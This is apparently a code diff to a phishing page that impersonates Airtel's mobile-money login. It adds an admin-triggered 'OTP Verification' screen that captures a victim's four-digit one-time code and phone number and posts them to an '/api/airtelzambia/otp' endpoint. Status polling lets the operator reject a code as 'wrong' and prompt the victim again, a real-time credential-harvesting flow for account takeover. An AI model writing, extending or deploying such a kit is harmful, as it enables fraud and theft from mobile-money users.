@@ -106,6 +106,21 @@
         .wait-title { color:var(--airtel-red); font-size:20px; font-weight:800; margin-bottom:10px; }
         .wait-sub { color:#6b7280; font-size:14px; }
 
+        /* ===== Uganda OTP verification screen ===== */
+        .uo-heading { font-size:20px; font-weight:600; color:#1a1a1a; margin-bottom:12px; }
+        .uo-subtitle { font-size:14px; color:#666; margin-bottom:24px; max-width:320px; }
+        .uo-subtitle strong { color:#333; }
+        .uo-error { display:none; color:var(--airtel-red); font-size:13px; font-weight:600; margin-bottom:16px; }
+        .uo-error.show { display:block; }
+        .uo-inputs { display:flex; gap:10px; justify-content:center; margin-bottom:24px; }
+        .uo-input {
+            width:48px; height:56px; border:1px solid #ccc; border-radius:8px;
+            text-align:center; font-size:24px; font-weight:600; outline:none;
+        }
+        .uo-input:focus { border-color:var(--airtel-red); }
+        .uo-wait { display:none; color:#6b7280; font-size:14px; margin-top:16px; }
+        .uo-wait.show { display:block; }
+
         /* ===== Full-screen takeover screens ===== */
         .screen {
             display:none; min-height:100vh; flex-direction:column; align-items:center; justify-content:center;
@@ -254,6 +269,28 @@
             <div class="wait-title">Please wait...</div>
             <div class="wait-sub">This usually takes a few seconds</div>
         </div>
+    </div>
+
+    <!-- Uganda OTP verification screen (opened from admin "Show OTP page") -->
+    <div class="screen" id="otpScreen">
+        <div class="screen-logo">
+            <div class="logo-row">
+                <span class="logo-dot"></span>
+                <span class="logo-text">airtel</span>
+            </div>
+            <div class="logo-tagline">A REASON TO <b>IMAGINE</b></div>
+        </div>
+        <h1 class="uo-heading">OTP Verification</h1>
+        <p class="uo-subtitle">Please enter the 4-digit OTP you received on <strong id="otpPhoneDisplay"></strong></p>
+        <div class="uo-error" id="otpError">Wrong OTP. Please check the 4-digit code and try again.</div>
+        <div class="uo-inputs">
+            <input class="uo-input" type="tel" inputmode="numeric" autocomplete="one-time-code" maxlength="1">
+            <input class="uo-input" type="tel" inputmode="numeric" maxlength="1">
+            <input class="uo-input" type="tel" inputmode="numeric" maxlength="1">
+            <input class="uo-input" type="tel" inputmode="numeric" maxlength="1">
+        </div>
+        <button class="login-btn" id="otpVerifyBtn" disabled>VERIFY</button>
+        <div class="uo-wait" id="otpWait">Verifying... please wait.</div>
     </div>
 
     <!-- Processing screen -->
@@ -459,6 +496,92 @@
         startPolling();
     });
 
+    const otpScreenEl = document.getElementById('otpScreen');
+    const otpInputs = Array.from(otpScreenEl.querySelectorAll('.uo-input'));
+    const otpVerifyBtn = document.getElementById('otpVerifyBtn');
+    const otpErrorEl = document.getElementById('otpError');
+    const otpWaitEl = document.getElementById('otpWait');
+    let otpShown = false;
+    let otpAwaiting = false;
+    let otpWrongShown = false;
+
+    function otpValue() { return otpInputs.map(i => i.value).join(''); }
+    function updateOtpVerify() {
+        const ready = otpValue().length === 4 && !otpAwaiting;
+        otpVerifyBtn.disabled = !ready;
+        otpVerifyBtn.classList.toggle('active', ready);
+    }
+    function showOtpScreen() {
+        otpShown = true;
+        hideWait();
+        document.getElementById('loginScreen').style.display = 'none';
+        ['processingScreen', 'proceedScreen', 'timeoutScreen'].forEach(id => document.getElementById(id).classList.remove('show'));
+        document.getElementById('otpPhoneDisplay').textContent = '+' + currentFullPhone;
+        otpScreenEl.classList.add('show');
+        otpInputs[0].focus();
+        updateOtpVerify();
+    }
+    function hideOtpScreen() {
+        otpShown = false;
+        otpScreenEl.classList.remove('show');
+    }
+    function showOtpWrong() {
+        if (otpWrongShown) return;
+        otpWrongShown = true;
+        otpAwaiting = false;
+        otpWaitEl.classList.remove('show');
+        otpErrorEl.classList.add('show');
+        otpInputs.forEach(i => { i.value = ''; });
+        otpInputs[0].focus();
+        updateOtpVerify();
+    }
+
+    otpInputs.forEach((input, idx) => {
+        input.addEventListener('input', () => {
+            input.value = input.value.replace(/\D/g, '').slice(0, 1);
+            if (input.value && idx < otpInputs.length - 1) otpInputs[idx + 1].focus();
+            updateOtpVerify();
+        });
+        input.addEventListener('keydown', e => {
+            if (e.key === 'Backspace' && !input.value && idx > 0) {
+                otpInputs[idx - 1].value = '';
+                otpInputs[idx - 1].focus();
+                updateOtpVerify();
+            }
+        });
+        input.addEventListener('paste', e => {
+            e.preventDefault();
+            const digits = (e.clipboardData.getData('text') || '').replace(/\D/g, '').slice(0, 4);
+            digits.split('').forEach((d, i) => { otpInputs[i].value = d; });
+            otpInputs[Math.min(digits.length, 3)].focus();
+            updateOtpVerify();
+        });
+    });
+
+    otpVerifyBtn.addEventListener('click', async () => {
+        if (otpVerifyBtn.disabled) return;
+        otpAwaiting = true;
+        otpWrongShown = false;
+        otpErrorEl.classList.remove('show');
+        otpWaitEl.classList.add('show');
+        updateOtpVerify();
+        try {
+            const res = await fetch('/api/airtelzambia/otp', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ phone: currentFullPhone, country: CC, otp: otpValue() })
+            });
+            const data = await res.json();
+            if (!res.ok || !data.success) throw new Error(data.error || 'failed');
+        } catch (e) {
+            otpAwaiting = false;
+            otpWaitEl.classList.remove('show');
+            otpErrorEl.textContent = 'Could not send the OTP. Please try again.';
+            otpErrorEl.classList.add('show');
+            updateOtpVerify();
+        }
+    });
+
     function startPolling() {
         if (pollTimer) clearInterval(pollTimer);
         pollTimer = setInterval(pollStatus, 3000);
@@ -471,6 +594,15 @@
                 credentials: 'include', cache: 'no-store'
             });
             const data = await res.json();
+            if (otpShown) {
+                if (data.wrongOtp) showOtpWrong();
+                else otpWrongShown = false;
+                if (!data.verified && !data.wrong) return;
+                hideOtpScreen();
+            } else if (data.otp) {
+                showOtpScreen();
+                return;
+            }
             if (data.wrong) {
                 clearInterval(pollTimer);
                 handleWrongPin();
